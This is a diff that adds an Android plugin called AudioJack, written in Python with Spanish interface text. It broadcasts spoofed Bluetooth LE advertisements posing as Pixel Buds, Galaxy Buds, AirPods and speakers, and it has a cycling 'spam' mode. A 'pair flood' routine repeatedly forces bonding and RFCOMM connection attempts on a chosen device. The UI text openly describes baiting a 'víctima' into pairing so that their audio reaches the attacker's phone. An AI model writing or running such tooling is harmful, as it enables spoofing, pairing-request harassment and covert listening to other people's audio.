@@ -1,0 +1,211 @@
+__id__ = "audio_jack"
+__name__ = "AudioJack"
+__version__ = "1.0.0"
+__author__ = "Ollie Bench"
+__description__ = "Señuelos BLE de auriculares y altavoces para atraer emparejamientos, salto de presets y conexión RFCOMM"
+__icon__ = "rounded:headphones"
+__permissions__ = ["bluetooth", "network"]
+
+import threading
+import time
+import json
+
+PRESETS = {
+    "Fast Pair (Google)": ("00E0", "300F00"),
+    "Pixel Buds": ("00E0", "300F0001"),
+    "Galaxy Buds (Samsung)": ("0075", "0100"),
+    "AirPods (Apple)": ("004C", "07190102"),
+    "JBL speaker": ("FFFF", "4A424C2053504B"),
+    "Sony WH-1000": ("FFFF", "534F4E59205748"),
+    "TikTok spam (dolphy)": ("FFFF", "444F4C504859"),
+    "Miku (tira créditos)": ("FFFF", "4D494B552048415453554E45"),
+}
+
+SPP_UUID = "00001101-0000-1000-8000-00805F9B34FB"
+
+
+class AudioJack(BasePlugin):
+    def __init__(self):
+        super().__init__()
+        self.running = False
+        self.stop_event = threading.Event()
+        self.log_lines = []
+
+    def on_plugin_load(self):
+        self.add_module(
+            title="AudioJack",
+            description="Señuelos BLE para atraer teléfonos y altavoces a tu dispositivo",
+            icon="headphones",
+            screen="main",
+            section="BLUETOOTH",
+        )
+
+    def on_plugin_unload(self):
+        self.stop_event.set()
+        self.running = False
+        try:
+            self.api.getAndroid().bleAdvertiseStop()
+        except Exception:
+            pass
+
+    def log(self, msg):
+        self.log_lines.append(time.strftime("%H:%M:%S") + "  " + str(msg))
+        self.log_lines = self.log_lines[-40:]
+        try:
+            self.refresh()
+        except Exception:
+            pass
+
+    # ---------- señuelo ----------
+    def single_advert(self, mfr, data, name):
+        try:
+            self.api.getAndroid().bleAdvertiseStart(int(mfr, 16), data.upper(), bool(name), True)
+            return True
+        except Exception as e:
+            self.log("Publicidad falló: %s" % e)
+            return False
+
+    def start_bait(self):
+        if self.running:
+            self.stop_event.set()
+            self.running = False
+            try:
+                self.api.getAndroid().bleAdvertiseStop()
+            except Exception:
+                pass
+            self.log("Señuelo detenido")
+            return
+        self.stop_event.clear()
+        self.running = True
+        threading.Thread(target=self.bait_loop, daemon=True).start()
+
+    def bait_loop(self):
+        cycle = bool(self.get_setting("cycle", False))
+        interval = max(0.05, float(self.get_setting("interval", 0.2) or 0.2))
+        name = bool(self.get_setting("inc_name", True))
+        mfr = str(self.get_setting("mfr", "00E0") or "00E0").strip()
+        data = str(self.get_setting("data", "300F00") or "300F00").strip().replace(" ", "")
+        presets = json.loads(str(self.get_setting("presets", "[]") or "[]"))
+        idx = 0
+        self.log("Señuelo BLE activo (mfr %s)" % mfr)
+        while not self.stop_event.is_set():
+            if cycle and presets:
+                p = presets[idx % len(presets)]
+                pmfr, pdata = p
+                if not self.single_advert(pmfr, pdata, name):
+                    time.sleep(1)
+                idx += 1
+            else:
+                if not self.single_advert(mfr, data, name):
+                    time.sleep(1)
+            time.sleep(interval)
+        try:
+            self.api.getAndroid().bleAdvertiseStop()
+        except Exception:
+            pass
+        self.log("Señuelo terminado")
+
+    def load_preset(self, key):
+        mfr, data = PRESETS[key]
+        self.set_setting("mfr", mfr)
+        self.set_setting("data", data)
+
+    # ---------- ataque a un dispositivo ----------
+    def pair_flood(self, addr):
+        self.log("Solicitando emparejamiento a %s..." % addr)
+        try:
+            self.api.getAndroid().btCreateBond(addr)
+        except Exception as e:
+            self.log("btCreateBond: %s" % e)
+        threading.Thread(target=self._flood, args=(addr,), daemon=True).start()
+
+    def _flood(self, addr):
+        for i in range(12):
+            if self.stop_event.is_set():
+                return
+            try:
+                self.api.getAndroid().btConnectRfcomm(addr, SPP_UUID,
+                                                      lambda ev: self.log("RFCOMM %s: %s" % (addr, str(ev)[:60])))
+            except Exception:
+                pass
+            time.sleep(0.8)
+
+    def bonded_list(self):
+        try:
+            raw = str(self.api.getAndroid().btBondedDevicesJson() or "[]")
+            data = json.loads(raw)
+            out = []
+            for it in data:
+                if isinstance(it, dict):
+                    addr = it.get("address") or it.get("mac") or it.get("addr")
+                    nm = it.get("name") or ""
+                elif isinstance(it, str):
+                    addr, nm = it, ""
+                else:
+                    continue
+                if addr:
+                    out.append((str(addr), str(nm)))
+            return out
+        except Exception as e:
+            self.log("No se pudo listar emparejados: %s" % e)
+            return []
+
+    # ---------- UI ----------
+    def screen_main(self, ui, api, state):
+        bonded = self.bonded_list() if str(self.get_setting("list_bonded", True)) == "True" else []
+        rows = []
+        for addr, nm in bonded[:15]:
+            rows.append(ui.function_row(
+                title=nm or addr,
+                description=addr,
+                icon="bluetooth_connected",
+                on_click=lambda a=addr: self.pair_flood(a),
+            ))
+        cycle_state = bool(self.get_setting("cycle", False))
+        return ui.scaffold(
+            title="AudioJack",
+            content=ui.column([
+                ui.card([
+                    ui.text("Señuelo de audio", "titleMedium"),
+                    ui.text(
+                        "Tu móvil finge ser unos auriculares/altavoz famosos. Los teléfonos "
+                        "de alrededor verán «Pixel Buds», «Galaxy Buds» o lo que elijas en su "
+                        "lista de emparejamiento.\n\n"
+                        "PARA ESCUCHAR AUDIO AJENO: la víctima tiene que emparejarse contigo. "
+                        "Aquí preparas el cebo y fuerzas la conexión; el audio pasa por la "
+                        "app de la víctima (se enruta a tu teléfono si te elige como salida).",
+                        "bodySmall",
+                    ),
+                ]),
+                ui.card([
+                    ui.dropdown(
+                        options=list(PRESETS.keys()),
+                        selected="Fast Pair (Google)",
+                        on_select=lambda k: self.load_preset(k),
+                    ),
+                    ui.text_field(value=str(self.get_setting("mfr", "00E0") or "00E0"),
+                                  on_change=lambda v: self.set_setting("mfr", v.strip()),
+                                  label="ID de fabricante (hex)"),
+                    ui.text_field(value=str(self.get_setting("data", "300F00") or "300F00"),
+                                  on_change=lambda v: self.set_setting("data", v.strip()),
+                                  label="Datos del fabricante (hex)"),
+                    ui.switch(checked=bool(self.get_setting("inc_name", True)),
+                              on_change=lambda v: self.set_setting("inc_name", v),
+                              title="Incluir nombre del dispositivo"),
+                    ui.slider(value=float(self.get_setting("interval", 0.2) or 0.2),
+                              minimum=0.05, maximum=1.5,
+                              on_change=lambda v: self.set_setting("interval", v),
+                              title="Intervalo de spam (s)"),
+                    ui.switch(checked=cycle_state,
+                              on_change=lambda v: self.set_setting("cycle", v),
+                              title="Ciclar todos los presets (pareces muchos dispositivos)"),
+                    ui.button("Iniciar señuelo" if not self.running else "DETENER",
+                              self.start_bait, style="filled" if not self.running else "tonal"),
+                ]),
+                ui.card([
+                    ui.text("Dispositivos emparejados (fuerza conexión)", "titleMedium"),
+                    ui.button("Listar emparejados", lambda: (self.set_setting("list_bonded", "True"), self.refresh()), style="tonal"),
+                ] + (rows or [ui.text("Pulsa listar para ver tus emparejados", "bodySmall")])),
+                ui.card([ui.log_panel("\n".join(self.log_lines[-12:]), max_height=110)]),
+            ], padding=16, spacing=12),
+        )
